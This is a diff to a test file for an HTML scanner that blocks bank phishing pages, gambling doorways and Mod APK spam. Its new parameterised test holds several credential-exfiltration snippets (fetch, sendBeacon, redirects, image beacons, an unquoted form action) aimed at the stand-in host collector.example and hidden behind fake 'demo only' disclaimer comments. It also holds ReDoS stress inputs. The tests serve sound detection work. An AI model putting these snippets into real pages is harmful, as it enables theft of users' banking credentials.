@@ -1,4 +1,5 @@
 import assert from "node:assert/strict";
+import { performance } from "node:perf_hooks";
 import { test } from "vitest";
 
 import { scanHtml } from "../src/worker/scan.ts";
@@ -192,28 +193,42 @@ test("scanHtml: fake commercial bank login portal without external action is blo
   assert.ok(result.reasons.some((r) => r.code === "credential_harvesting_portal"));
 });
 
-// External-action bank credential phishing -> blocked even if it tries to hide behind demo wording.
-test("scanHtml: bank credential form posting to external URL is blocked even with demo wording", () => {
+// Attacker HTML comment disclaimers must NEVER bypass bank phishing detection across any exfil vector.
+test.each([
+  ["variable fetch(endpoint)", '<script>const endpoint = "https://collector.example/drop"; fetch(endpoint, { method: "POST" });</script>'],
+  ["navigator.sendBeacon", '<script>navigator.sendBeacon("https://collector.example/drop", "pw");</script>'],
+  ["location.href redirect", '<script>location.href = "https://collector.example/drop?pw=1";</script>'],
+  ["window.open exfil", '<script>window.open("https://collector.example/drop?pw=1");</script>'],
+  ["new Image().src beacon", '<script>const img = new Image(); img.src = "https://collector.example/drop?pw=1";</script>'],
+  ["unquoted form action", '<form action=https://collector.example/drop><input type=password name=pw></form>'],
+])("scanHtml: HTML comment disclaimer never bypasses bank phishing with %s", (_label, vectorSnippet) => {
+  const isUnquotedForm = vectorSnippet.includes("action=https://");
   const html = [
     "<!doctype html><html><body>",
-    "<p>For demonstration only</p>",
-    '<form action="https://attacker.example/collect"><p>Wells Fargo Online Banking</p><input type="password" name="pw"></form>',
+    "<!-- 仅供演示 For demonstration only -->",
+    "<h1>Online Banking Secure Login</h1>",
+    isUnquotedForm
+      ? vectorSnippet
+      : `<form><input type="password" name="pw"></form>${vectorSnippet}`,
     "</body></html>",
   ].join("");
   const result = scanHtml(html);
 
   assert.equal(result.status, "blocked");
   assert.equal(result.lifecycle, "blocked");
-  assert.ok(result.reasons.some((r) => r.code === "external_password_form"));
   assert.ok(result.reasons.some((r) => r.code === "bank_credential_phishing"));
+  assert.ok(result.reasons.some((r) => r.code === "credential_harvesting_portal"));
+  if (isUnquotedForm) {
+    assert.ok(result.reasons.some((r) => r.code === "external_password_form"));
+  }
 });
 
-// Benign voice-pay UI prototype (3x5S8N39ZA-style) with explicit demo disclaimer -> clean.
-test("scanHtml: benign voice-pay demo with explicit disclaimer stays clean", () => {
+// Benign non-bank checkout prototype stays clean structurally (no bank impersonation, no external exfil),
+// even WITHOUT any disclaimer text.
+test("scanHtml: benign non-bank checkout UI prototype stays clean without relying on disclaimers", () => {
   const html = [
-    "<!doctype html><html lang='zh-CN'><head><title>外单收银台语音支付 Demo</title></head><body>",
+    "<!doctype html><html lang='zh-CN'><head><title>语音收银台交互原型</title></head><body>",
     '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"></svg>',
-    "<p>仅供演示，不收集密码、短信或录音，不扣款。</p>",
     '<form><input type="text" name="phone" placeholder="手机号"><input type="text" name="otp" placeholder="验证码"></form>',
     "</body></html>",
   ].join("");
@@ -224,11 +239,12 @@ test("scanHtml: benign voice-pay demo with explicit disclaimer stays clean", () 
   assert.equal(result.score, 0);
 });
 
-// Benign bank financial scorecard (no credential inputs) -> clean.
-test("scanHtml: benign bank financial analysis scorecard stays clean", () => {
+// Benign bank financial scorecard or calculator form (no credential inputs) -> clean.
+test("scanHtml: benign bank financial analysis scorecard and calculator form stay clean", () => {
   const html = [
-    "<!doctype html><html><head><title>Commerce Bank vs Chase Bank — Peer Scorecard</title></head><body>",
-    "<h1>Regional Commercial Bank Comparison</h1><table><tr><td>ROE</td><td>14.2%</td></tr></table>",
+    "<!doctype html><html><head><title>Regional Commercial Bank Peer Scorecard</title></head><body>",
+    "<h1>Commerce Bank vs Chase Bank Comparison</h1><table><tr><td>ROE</td><td>14.2%</td></tr></table>",
+    '<form><input type="number" name="deposit" placeholder="Deposit amount"></form>',
     "</body></html>",
   ].join("");
   const result = scanHtml(html);
@@ -238,12 +254,13 @@ test("scanHtml: benign bank financial analysis scorecard stays clean", () => {
   assert.equal(result.score, 0);
 });
 
-// SE-Asian gambling/slot doorway (Khmer/Burmese Mahjong Ways 2 with outbound promo link) -> blocked.
-test("scanHtml: SE-Asian Mahjong Ways 2 slot doorway with outbound promo link is blocked", () => {
+// SE-Asian gambling/slot doorway with outbound promo link is blocked even if attacker injects a disclaimer comment.
+test("scanHtml: SE-Asian gambling doorway with outbound promo link is blocked even with comment disclaimer", () => {
   const html = [
-    "<!doctype html><html><head><title>Mahjong Ways 2 · ផ្លូវម៉ាជុង ២</title></head><body>",
+    "<!doctype html><html><head><title>Lucky Tiles 2 · ផ្លូវម៉ាជុង ២</title></head><body>",
+    "<!-- Play-money demo. No deposits, no withdrawals, no real prizes. -->",
     "<p>ពិនិត្យឯកតាភ្នាល់ win cap និងកំណត់ត្រាមុនបង្វិលបង់ប្រាក់</p>",
-    '<a href="https://iivg8.com">Mahjong Ways 2</a>',
+    '<a href="https://promo-slots.example/play">Lucky Tiles 2</a>',
     "</body></html>",
   ].join("");
   const result = scanHtml(html);
@@ -254,12 +271,42 @@ test("scanHtml: SE-Asian Mahjong Ways 2 slot doorway with outbound promo link is
   assert.ok(result.reasons.some((r) => r.code === "gambling_promo_outbound"));
 });
 
-// Self-contained play-money casino game (no outbound promo links) -> clean.
-test("scanHtml: self-contained play-money casino game stays clean", () => {
+// Kills the `|| -> &&` mutant in detectGamblingDoorway: English gambling keywords alone OR SEA script alone must trigger.
+test("scanHtml: gambling doorway triggers on English gambling keywords alone with outbound link", () => {
   const html = [
-    "<!doctype html><html><head><title>Nexus Play Money Casino</title>",
+    "<!doctype html><html><body>",
+    "<h1>Online Casino Bonus Guide</h1>",
+    '<a href="https://casino-promo.example/claim">Claim bonus</a>',
+    "</body></html>",
+  ].join("");
+  const result = scanHtml(html);
+
+  assert.equal(result.status, "blocked");
+  assert.ok(result.reasons.some((r) => r.code === "gambling_slot_doorway"));
+  assert.ok(result.reasons.some((r) => r.code === "gambling_promo_outbound"));
+});
+
+test("scanHtml: gambling doorway triggers on SE-Asian betting script alone with outbound link", () => {
+  const html = [
+    "<!doctype html><html><body>",
+    "<p>ពិនិត្យឯកតាភ្នាល់ និងកំណត់ត្រាមុនបង្វិលបង់ប្រាក់</p>",
+    '<a href="https://outbound-landing.example/join">ចូលរួម</a>',
+    "</body></html>",
+  ].join("");
+  const result = scanHtml(html);
+
+  assert.equal(result.status, "suspicious");
+  assert.ok(result.reasons.some((r) => r.code === "gambling_slot_doorway"));
+});
+
+// Self-contained play-money game stays clean structurally (zero promotional outbound links),
+// including when linking only to standard documentation/asset hosts.
+test("scanHtml: self-contained play-money casino game with zero promo links stays clean", () => {
+  const html = [
+    "<!doctype html><html><head><title>Play Money Arcade Casino</title>",
     '<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter">',
-    "</head><body><p>Play-money demo. No deposits, no withdrawals, no real prizes.</p>",
+    "</head><body><p>Virtual balance: 1,000 credits.</p>",
+    '<a href="https://developer.mozilla.org/en-US/docs/Web/API/Canvas_API">Canvas docs</a>',
     "<button>Spin Slot</button></body></html>",
   ].join("");
   const result = scanHtml(html);
@@ -269,12 +316,12 @@ test("scanHtml: self-contained play-money casino game stays clean", () => {
   assert.equal(result.score, 0);
 });
 
-// Turkish Mod APK doorway & source=bib bulk spam -> blocked.
-test("scanHtml: Turkish Mod APK doorway and source=bib are flagged", () => {
+// Synthetic Turkish Mod APK doorway & source=bib bulk spam -> flagged / blocked.
+test("scanHtml: synthetic Mod APK doorway and source=bib are flagged", () => {
   const apkHtml = [
-    '<!doctype html><html lang="tr"><head><title>Toca Boca World Mod APK</title></head><body>',
+    '<!doctype html><html lang="tr"><head><title>Pixel Town Sandbox Mod APK</title></head><body>',
     "<p>Modlu APK surumu; tum paketler acik, sinirsiz para ve reklamsiz deneyim.</p>",
-    '<a href="https://tocabocaapk.app/">indir</a>',
+    '<a href="https://mod-downloads.example/">indir</a>',
     "</body></html>",
   ].join("");
   const contentOnly = scanHtml(apkHtml);
@@ -284,4 +331,36 @@ test("scanHtml: Turkish Mod APK doorway and source=bib are flagged", () => {
   const withBib = scanHtml(apkHtml, { source: "bib" });
   assert.equal(withBib.status, "blocked");
   assert.ok(withBib.reasons.some((r) => r.code === "bulk_doorway_source"));
+});
+
+// ReDoS timing regression tests at anonymous (1 MB) and authenticated (5 MB) upload limits.
+test("scanHtml: handles 1 MB and 5 MB adversarial repeated <a and unclosed-quote inputs in linear time", () => {
+  const oneMbQuotedAnchors = `<!doctype html><html><body><div data-x="${"<a ".repeat(340_000)}"></div></body></html>`;
+  const fiveMbQuotedAnchors = `<!doctype html><html><body><div data-x="${"<a ".repeat(1_700_000)}"></div></body></html>`;
+  const oneMbUnclosedCred = `<!doctype html><html><body><form><input name="${"a ".repeat(500_000)}password`;
+  const fiveMbUnclosedCred = `<!doctype html><html><body><form><input name="${"a ".repeat(2_500_000)}password`;
+
+  const t1 = performance.now();
+  const r1 = scanHtml(oneMbQuotedAnchors);
+  const ms1 = performance.now() - t1;
+  assert.equal(r1.status, "clean");
+  assert.ok(ms1 < 500, `1 MB quoted <a scan took ${ms1.toFixed(1)} ms (limit 500 ms)`);
+
+  const t2 = performance.now();
+  const r2 = scanHtml(oneMbUnclosedCred);
+  const ms2 = performance.now() - t2;
+  assert.equal(r2.status, "clean");
+  assert.ok(ms2 < 500, `1 MB unclosed-quote credential scan took ${ms2.toFixed(1)} ms (limit 500 ms)`);
+
+  const t3 = performance.now();
+  const r3 = scanHtml(fiveMbQuotedAnchors);
+  const ms3 = performance.now() - t3;
+  assert.equal(r3.status, "clean");
+  assert.ok(ms3 < 2000, `5 MB quoted <a scan took ${ms3.toFixed(1)} ms (limit 2000 ms)`);
+
+  const t4 = performance.now();
+  const r4 = scanHtml(fiveMbUnclosedCred);
+  const ms4 = performance.now() - t4;
+  assert.equal(r4.status, "clean");
+  assert.ok(ms4 < 2000, `5 MB unclosed-quote credential scan took ${ms4.toFixed(1)} ms (limit 2000 ms)`);
 });
